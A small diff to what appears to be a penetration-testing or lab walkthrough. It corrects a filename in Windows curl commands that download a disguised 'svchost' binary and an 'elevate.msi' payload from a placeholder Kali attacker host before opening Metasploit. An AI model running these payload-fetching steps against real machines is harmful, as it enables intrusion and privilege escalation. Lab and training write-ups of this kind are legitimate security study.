@@ -69,7 +69,7 @@ python3 -m http.server 8000
 WINDOWS:<br>
 ```
 curl.exe http://<KALI_IP>:8000/svchost.exe -o svchost64.exe
-curl.exe http://<KALI_IP>:8000/elevate.exe -o elevate.msi
+curl.exe http://<KALI_IP>:8000/elevate.msi -o elevate.msi
 ```
 Now back on Kali, open msf console:
 ```
